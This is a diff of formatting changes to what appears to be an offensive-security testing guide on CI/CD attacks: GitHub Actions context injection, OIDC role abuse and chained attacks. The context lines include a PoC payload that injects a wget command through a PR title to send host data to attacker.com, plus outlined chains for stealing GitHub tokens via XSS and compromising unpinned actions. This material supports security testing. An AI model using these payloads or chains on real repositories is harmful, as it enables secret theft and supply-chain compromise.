@@ -82,7 +82,7 @@ GitHub Actions exposes PR/issue data as context variables. If injected into a
 
 ### Injectable Contexts (always check these)
 
-```
+```text
 github.event.pull_request.title
 github.event.pull_request.body
 github.event.pull_request.head.ref        ← branch names
@@ -99,7 +99,7 @@ github.event.inputs.*                      ← workflow_dispatch inputs
 
 ### PoC Payload
 
-```
+```text
 # PR title / issue title payload:
 "; wget -q -O- attacker.com/$(cat /etc/hostname | base64) #
 ```
@@ -264,7 +264,7 @@ grep -rn 'id-token.*write\|configure-aws-credentials\|google-github-actions\|azu
 
 ### What to Check
 
-```
+```text
 1. What role does the workflow assume? (aws:role: ARN in workflow or secrets)
 2. Is the trust policy scoped to a specific branch? (ref:refs/heads/main)
 3. Can you trigger this from a fork or feature branch?
@@ -324,7 +324,7 @@ grep -rn 'index-url\|extra-index-url' requirements.txt pip.conf setup.py
 
 ### Chain A: IDOR → CI/CD Secret Read
 
-```
+```text
 1. IDOR on /api/repos/{id}/settings → read CI/CD config
 2. Config references internal secret names
 3. Workflow injection to exfil those secrets
@@ -333,7 +333,7 @@ grep -rn 'index-url\|extra-index-url' requirements.txt pip.conf setup.py
 
 ### Chain B: XSS → GitHub Token Theft
 
-```
+```text
 1. Stored XSS on internal GitHub Enterprise
 2. JS payload reads document.cookie / localStorage for GITHUB_TOKEN
 3. Token used to trigger workflow with malicious inputs
@@ -342,7 +342,7 @@ grep -rn 'index-url\|extra-index-url' requirements.txt pip.conf setup.py
 
 ### Chain C: Supply Chain → Production Push
 
-```
+```text
 1. Find unpinned action (e.g., uses: corp/internal-action@main)
 2. Fork or compromise corp/internal-action
 3. Merge malicious code
